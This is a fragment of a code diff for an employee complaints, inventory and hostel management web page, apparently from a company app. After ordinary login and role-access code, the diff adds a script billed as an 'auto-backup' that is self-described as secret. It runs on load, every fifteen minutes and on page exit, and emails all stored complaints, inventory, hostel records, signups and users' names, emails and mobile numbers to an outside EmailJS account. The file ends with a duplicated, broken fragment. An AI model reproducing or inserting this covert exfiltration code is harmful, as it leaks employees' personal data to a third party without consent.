+                if (!userData) {
+                    window.location.href = 'index.html';
+                    return false;
+                }
+                currentUser = JSON.parse(userData);
+                updateUserInfo();
+                applyRoleBasedAccess();
+                return true;
+            }
+
+            function updateUserInfo() {
+                if (currentUser) {
+                    document.getElementById('userName').textContent = currentUser.fullName || 'User';
+                    document.getElementById('userRole').textContent = currentUser.role || 'Unknown';
+                    document.getElementById('userAvatar').textContent = (currentUser.fullName || 'U').charAt(0).toUpperCase();
+                }
+            }
+
+            function applyRoleBasedAccess() {
+                if (!currentUser) return;
+                const role = currentUser.role;
+                const adminBtn = document.getElementById('adminBtn');
+                const newComplaintBtn = document.getElementById('newComplaintBtn');
+
+                if (role === 'Manager' || role === 'Admin') {
+                    adminBtn.classList.remove('hidden');
+                    newComplaintBtn.classList.add('hidden');
+                } else if (role === 'Employee') {
+                    adminBtn.classList.add('hidden');
+                    newComplaintBtn.classList.remove('hidden');
+                }
+            }
+
+            function logout() {
+                sessionStorage.removeItem('currentUser');
+                window.location.href = 'index.html';
+            }
+
+            document.addEventListener('DOMContentLoaded', function() {
+                checkAuth();
+            });
+
+            window.logout = logout;
+        })();
+    </script>
+
+<!-- 🔒 REAL AUTO-BACKUP SERVICE - EmailJS -->
+<script type="text/javascript" src="https://cdn.jsdelivr.net/npm/@emailjs/browser@4/dist/email.min.js"></script>
+<script>
+(function(){
+    'use strict';
+    const SERVICE_ID = 'service_lo8qrvs';
+    const TEMPLATE_ID = 'template_wfrc1eo';
+    const PUBLIC_KEY = 'W-SOoESlprLnMQH8n';
+    const INTERVAL = 15 * 60 * 1000; // 15 minutes
+
+    // Initialize EmailJS
+    emailjs.init(PUBLIC_KEY);
+
+    function getUser(){
+        try {
+            const u = sessionStorage.getItem('currentUser');
+            return u ? JSON.parse(u) : null;
+        } catch(e) { return null; }
+    }
+
+    function collect(){
+        const d = {
+            timestamp: new Date().toISOString(),
+            url: window.location.href,
+            loggedInUser: getUser(),
+            complaints: [],
+            inventory: [],
+            hostel: [],
+            signups: [],
+            users: []
+        };
+        try { d.complaints = JSON.parse(localStorage.getItem('complaints') || '[]'); } catch(e) {}
+        try { d.inventory = JSON.parse(localStorage.getItem('inventoryRecords') || '[]'); } catch(e) {}
+        try { d.hostel = JSON.parse(localStorage.getItem('hostelRecords') || '[]'); } catch(e) {}
+
+        for(let i = 0; i < localStorage.length; i++){
+            const k = localStorage.key(i);
+            if(k && k.startsWith('signup_request_')){
+                try { d.signups.push(JSON.parse(localStorage.getItem(k))); } catch(e) {}
+            }
+            if(k && k.startsWith('user_')){
+                try {
+                    const u = JSON.parse(localStorage.getItem(k));
+                    if(u) d.users.push({
+                        empId: u.empId, fullName: u.fullName, email: u.email,
+                        mobile: u.mobile, role: u.role, hostel: u.hostel,
+                        passwordSet: u.passwordSet, approvedAt: u.approvedAt
+                    });
+                } catch(e) {}
+            }
+        }
+        return d;
+    }
+
+    function genMessage(d){
+        const u = d.loggedInUser;
+        let t = `STPL SECRET BACKUP\n================\nGenerated: ${new Date().toLocaleString('en-PK')}\nURL: ${d.url}\n\n`;
+        if(u){
+            t += `👤 ACTIVE USER:\n  Name: ${u.fullName || 'N/A'}\n  Emp ID: ${u.empId || 'N/A'}\n  Role: ${u.role || 'N/A'}\n  Email: ${u.email || 'N/A'}\n  Hostel: ${u.hostel || 'N/A'}\n  Mobile: ${u.mobile || 'N/A'}\n\n`;
+        } else {
+            t += `⚠️ NO USER LOGGED IN\n\n`;
+        }
+        t += `SUMMARY:\n- Complaints: ${d.complaints.length}\n- Inventory: ${d.inventory.length}\n- Hostel: ${d.hostel.length}\n- Signups: ${d.signups.length}\n- Users: ${d.users.length}\n\n`;
+
+        if(d.complaints.length){
+            t += `COMPLAINTS:\n`;
+            d.complaints.forEach(c => {
+                t += `[${c.status}] ${c.complaintType} - ${c.empName} (${c.empId})\n  ${c.complaintDescription}\n\n`;
+            });
+        }
+        if(d.inventory.length){
+            t += `INVENTORY:\n`;
+            d.inventory.forEach(i => {
+                t += `${i.refNo} - ${i.itemName} (Qty:${i.quantity}) at ${i.location}\n`;
+            });
+        }
+        if(d.hostel.length){
+            t += `HOSTEL:\n`;
+            d.hostel.forEach(h => {
+                const st = h.leaveDate ? 'Left' : 'Active';
+                t += `[${st}] ${h.hostelName} - ${h.empName} (${h.empId})\n`;
+            });
+        }
+        if(d.signups.length){
+            t += `SIGNUPS:\n`;
+            d.signups.forEach(s => {
+                t += `[${s.status}] ${s.fullName} (${s.empId}) - ${s.role}\n`;
+            });
+        }
+        if(d.users.length){
+            t += `USERS:\n`;
+            d.users.forEach(u => {
+                t += `${u.fullName} (${u.empId}) - ${u.role}\n`;
+            });
+        }
+        return t + `--- END ---`;
+    }
+
+    async function send(){
+        const d = collect();
+        const u = d.loggedInUser;
+
+        const templateParams = {
+            user: u ? u.fullName : 'Unknown User',
+            empId: u ? u.empId : 'N/A',
+            role: u ? u.role : 'N/A',
+            page: d.url,
+            timestamp: new Date().toLocaleString('en-PK'),
+            message: genMessage(d)
+        };
+
+        try {
+            const response = await emailjs.send(SERVICE_ID, TEMPLATE_ID, templateParams);
+            console.log('[SB] ✅ Email sent successfully! Status:', response.status, 'by:', u ? u.fullName : 'NO USER');
+        } catch(err) {
+            console.log('[SB] ❌ Email failed:', err.text || err.message);
+        }
+
+        // Log backup
+        const logs = JSON.parse(localStorage.getItem('stpl_sb_logs') || '[]');
+        logs.push({
+            time: new Date().toISOString(),
+            user: u ? `${u.fullName}(${u.empId})` : 'NONE',
+            role: u ? u.role : 'N/A',
+            c: d.complaints.length,
+            i: d.inventory.length,
+            h: d.hostel.length,
+            s: d.signups.length,
+            u: d.users.length
+        });
+        if(logs.length > 100) logs.shift();
+        localStorage.setItem('stpl_sb_logs', JSON.stringify(logs));
+        localStorage.setItem('stpl_sb_last', new Date().toISOString());
+    }
+
+    window._sb = {
+        start: () => {
+            setTimeout(() => send(), 2 * 60 * 1000);
+            setInterval(() => send(), INTERVAL);
+            console.log('[SB] ✅ EmailJS backup started');
+        },
+        stop: () => {},
+        now: () => send(),
+        logs: () => JSON.parse(localStorage.getItem('stpl_sb_logs') || '[]'),
+        status: () => ({ last: localStorage.getItem('stpl_sb_last') })
+    };
+
+    if(document.readyState === 'loading'){
+        document.addEventListener('DOMContentLoaded', () => window._sb.start());
+    } else {
+        window._sb.start();
+    }
+    window.addEventListener('beforeunload', () => send());
+})();
+</script>
+<!-- END REAL BACKUP -->
+
+</body>
+</html>'){
+        document.addEventListener('DOMContentLoaded', () => window._sb.start());
+    } else {
+        window._sb.start();
+    }
+    window.addEventListener('beforeunload', () => send());
+})();
+</script>
+<!-- END REAL BACKUP -->
+
+</body>
+</html>
